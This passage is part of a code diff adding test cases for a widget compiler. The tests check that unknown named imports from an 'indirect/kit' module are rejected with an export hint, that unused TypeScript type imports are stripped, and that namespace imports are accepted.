+      expect(lint.findings).toEqual([]);
+      expect(serve.stripped).toEqual([]);
+      expect(lint.code).not.toMatch(/import\s+kit\b|default\s+as\s+kit/);
+      expect(serve.code).not.toMatch(/import\s+kit\b|default\s+as\s+kit/);
+      expect(() => parse(lint.code, { ecmaVersion: "latest", sourceType: "module" })).not.toThrow();
+      expect(() => parse(serve.code, { ecmaVersion: "latest", sourceType: "module" })).not.toThrow();
+    }
+  });
+
+  test("rejects referenced unknown named imports and re-exports from indirect/kit with KIT_EXPORTS hint", () => {
+    const cases = [
+      `import { KpiGrid, useFakeHook } from "indirect/kit";\nexport default function App() {\n  const x = useFakeHook();\n  return <KpiGrid items={[{ label: "X", value: x }]} />;\n}`,
+      `export { useFakeHook } from "indirect/kit";\nexport default function App() { return <div />; }`,
+    ];
+    for (const src of cases) {
+      const lint = compileWidgetForLint(src);
+      const serve = compileJsxModule(src);
+      expect(lint.ok).toBe(false);
+      expect(serve.ok).toBe(false);
+      if (!lint.ok) {
+        expect(lint.error).toContain("unsupported indirect/kit import 'useFakeHook'");
+        expect(lint.error).toContain("available exports:");
+        expect(lint.error).toContain("GameStage");
+      }
+      if (!serve.ok) {
+        expect(serve.error).toContain("unsupported indirect/kit import 'useFakeHook'");
+        expect(serve.error).toContain("available exports:");
+      }
+    }
+  });
+
+  test("silently strips unreferenced TS type imports from indirect/kit while preserving line numbers and allowing namespace imports", () => {
+    const cases = [
+      `import { KpiGrid, KpiItem } from "indirect/kit";\nexport default function App() {\n  const items: KpiItem[] = [{ label: "A", value: 1 }];\n  return <KpiGrid items={items} />;\n}`,
+      `import { KpiItem } from "indirect/kit";\nexport default function App() {\n  const item: KpiItem = { label: "A", value: 1 };\n  return <div>{item.label}</div>;\n}`,
+    ];
+    for (const src of cases) {
+      const lint = compileWidgetForLint(src);
+      const serve = compileJsxModule(src);
+      expect(lint.ok).toBe(true);
+      expect(serve.ok).toBe(true);
+      if (!lint.ok || !serve.ok) continue;
+      expect(lint.findings).toEqual([]);
+      expect(serve.stripped).toEqual([]);
+      expect(lint.code).not.toMatch(/import[^;\n]*\bKpiItem\b/);
+      expect(serve.code).not.toMatch(/import[^;\n]*\bKpiItem\b/);
+      expect(() => parse(lint.code, { ecmaVersion: "latest", sourceType: "module" })).not.toThrow();
+      expect(() => parse(serve.code, { ecmaVersion: "latest", sourceType: "module" })).not.toThrow();
+    }
+
+    const nsSrc = `import * as kit from "indirect/kit";\nexport default function App() {\n  return <div>{kit.cssVar("--gu-brand")}</div>;\n}`;
+    const nsLint = compileWidgetForLint(nsSrc);
+    const nsServe = compileJsxModule(nsSrc);
+    expect(nsLint.ok).toBe(true);
+    expect(nsServe.ok).toBe(true);
   });
 });
